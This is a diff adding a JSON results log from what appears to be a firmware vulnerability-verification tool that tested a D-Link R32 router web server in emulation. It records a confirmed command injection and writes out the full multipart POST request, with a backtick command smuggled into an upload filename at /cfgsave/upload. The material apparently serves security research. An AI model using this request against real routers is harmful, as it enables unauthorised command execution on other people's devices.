@@ -1,0 +1,100 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 0,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 1
+  },
+  "verdicts": {
+    "dynamic_confirmed": 1,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": 0,
+    "signal": "",
+    "elapsed": 1.9,
+    "resp": "HTTP/1.1 303 See Other\r\nContent-Type: text/html\r\nLocation: \r\nContent-Length: 18446744073709551615\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>303 See Other</TITLE></HEAD>\n",
+    "resp_len": 341,
+    "runtime": "chroot+qemu-aarch64",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "sub_417280",
+      "address": "0x417280",
+      "endpoint": "/cfgsave/upload",
+      "source": "multipart_filename",
+      "source_param": "filename",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "v41",
+      "verdict": "dynamic_confirmed",
+      "rows": [
+        {
+          "req": {
+            "function": "sub_417280",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "module",
+            "value": "x.tar.gz`touch${IFS}r32_dyn_proof`x.tar.gz",
+            "path": "/cfgsave/upload",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "multipart/form-data; boundary=----mangoBoundary42",
+              "Content-Length": "195",
+              "Connection": "close"
+            },
+            "body": "------mangoBoundary42\r\nContent-Disposition: form-data; name=\"module\"; filename=\"x.tar.gz`touch${IFS}r32_dyn_proof`x.tar.gz\"\r\nContent-Type: application/octet-stream\r\n\r\nA\r\n------mangoBoundary42--\r\n",
+            "channel": "multipart",
+            "desc": "multipart filename 塞 42 字节 命令注入"
+          },
+          "result": {
+            "status": "exec-confirmed",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 4.7,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-aarch64",
+            "stderr": "",
+            "effect": ""
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "aarch64",
+    "runtime": "chroot+qemu-aarch64",
+    "binary": "/home/vboxuser/cross-fw/dlink-r32/rootfs/usr/bin/httpd",
+    "binary_sha256": "2a453738349ada7989b64307a7b1ccde620c5ca30f632b6984a0af9f8d314119",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "touch r32_dyn_proof",
+    "check": "/r32_dyn_proof",
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/cross-fw/dlink-r32/rootfs",
+    "host": "127.0.0.1",
+    "bootstrap_path": null
+  },
+  "generated_at": 1797843917.7662432,
+  "binary": "/home/vboxuser/cross-fw/dlink-r32/rootfs/usr/bin/httpd"
+}
